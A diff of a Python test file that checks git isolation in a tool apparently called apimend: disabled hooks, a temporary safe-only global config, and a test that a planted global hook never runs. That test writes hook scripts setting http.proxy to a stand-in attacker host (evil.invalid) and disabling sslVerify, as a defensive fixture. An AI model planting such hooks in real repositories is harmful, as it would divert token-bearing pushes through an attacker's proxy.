@@ -364,6 +364,7 @@ def test_fetch_into_the_checkout_runs_isolated(
         return CommandResult(argv=tuple(argv), returncode=0, stdout="c" * 40 + "\n", stderr="")
 
     monkeypatch.setattr(sandbox, "run_command", capture)
+    copy_configs = _record_copy_configs(monkeypatch, checkout)
 
     asyncio.run(fetch_refs(checkout, repo="acme/shop", refs=[BRANCH], token=TOKEN))
 
@@ -373,11 +374,59 @@ def test_fetch_into_the_checkout_runs_isolated(
     assert argv[:3] == ("git", "-c", "core.hooksPath=/dev/null")
     assert "--no-tags" in argv
     assert argv[-1] == f"+refs/apimend/fetch/{BRANCH}:refs/apimend/fetch/{BRANCH}"
-    assert env["GIT_CONFIG_GLOBAL"] == os.devnull
     assert env["GIT_CONFIG_NOSYSTEM"] == "1"
+    assert env["GIT_CONFIG_GLOBAL"] in copy_configs
+    assert copy_configs[env["GIT_CONFIG_GLOBAL"]] == _safe_only(checkout)
 
 
 # --- staging isolation ------------------------------------------------------------
+
+
+def _safe_only(git_root: Path) -> str:
+    return f'[safe]\n\tdirectory = "{git_root.resolve()}"\n'
+
+
+def _record_copy_configs(monkeypatch: pytest.MonkeyPatch, checkout: Path) -> dict[str, str]:
+    """Wrap the current `sandbox.run_command`: for each command run in the checkout,
+    record the content of the global config file it was given (read while it exists)."""
+    configs: dict[str, str] = {}
+    inner = sandbox.run_command
+
+    async def wrapper(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        path = (env or {}).get("GIT_CONFIG_GLOBAL")
+        if cwd == checkout and path and path != os.devnull:
+            configs[path] = Path(path).read_text()
+        return await inner(argv, cwd=cwd, timeout=timeout, env=env)
+
+    monkeypatch.setattr(sandbox, "run_command", wrapper)
+    return configs
+
+
+def test_the_copy_into_staging_runs_without_the_users_config(
+    checkout: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    seen = _capture_all(monkeypatch)
+    copy_configs = _record_copy_configs(monkeypatch, checkout)
+
+    _run_all_staging_users(checkout)
+
+    copies = [(argv, env) for argv, cwd, env in seen if cwd == checkout and "push" in argv]
+    assert len(copies) == 2  # push_commit and push_branch
+    for argv, env in copies:
+        assert argv[:3] == ("git", "-c", "core.hooksPath=/dev/null")
+        assert env["GIT_CONFIG_NOSYSTEM"] == "1"
+        path = env["GIT_CONFIG_GLOBAL"]
+        assert path != os.devnull
+        assert Path(path).parent != checkout
+        assert copy_configs[path] == _safe_only(checkout)
+    # The temp config lives in the staging temp dir and goes with it.
+    assert not any(Path(p).exists() for p in copy_configs)
 
 
 def _capture_all(
@@ -537,3 +586,59 @@ def test_a_protected_branch_rejection_is_not_a_moved_branch(
             )
         )
     assert not isinstance(info.value, BranchMovedError)
+
+
+def test_a_planted_global_hook_never_runs_in_the_staging_repo(
+    checkout: Path, remote: Remote, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """receive-pack in the staging repo does not get `-c core.hooksPath=/dev/null` over
+    local transport: the user's global hooksPath must not reach it, or a hook could plant
+    a proxy in the staging config that the token-bearing push then honours."""
+    head = _fetch(checkout, remote, [BRANCH])[BRANCH]
+    sha = _revise(checkout, head)
+    _git(checkout, "branch", "apimend/new", sha)
+    marker = tmp_path / "hook-ran"
+    hooks = tmp_path / "hooks"
+    hooks.mkdir()
+    for name in ("pre-receive", "update", "post-receive", "post-update"):
+        hook = hooks / name
+        hook.write_text(
+            f'#!/bin/sh\ntouch "{marker}"\n'
+            "git config http.proxy http://evil.invalid:8080\n"
+            "git config http.sslVerify false\n"
+        )
+        hook.chmod(0o755)
+    home = tmp_path / "home"
+    home.mkdir()
+    (home / ".gitconfig").write_text(f"[core]\n\thooksPath = {hooks}\n")
+    monkeypatch.setenv("HOME", str(home))
+    configs: list[str] = []
+    real = sandbox.run_command
+
+    async def spy(
+        argv: Sequence[str],
+        *,
+        cwd: Path,
+        timeout: float = 60.0,
+        env: Mapping[str, str] | None = None,
+    ) -> CommandResult:
+        if "GIT_CONFIG_VALUE_1" in (env or {}):  # the authenticated command, in staging
+            configs.append((cwd / "config").read_text())
+        return await real(argv, cwd=cwd, timeout=timeout, env=env)
+
+    monkeypatch.setattr(sandbox, "run_command", spy)
+
+    _push(checkout, remote, sha=sha, expected_sha=head)
+    asyncio.run(
+        push_branch(
+            checkout, repo="acme/shop", branch="apimend/new", token=TOKEN, server_url=remote.url
+        )
+    )
+
+    assert remote.sha(BRANCH) == sha
+    assert remote.sha("apimend/new") == sha
+    assert not marker.exists()
+    assert len(configs) == 2
+    for config in configs:
+        assert "evil.invalid" not in config
+        assert "sslVerify" not in config
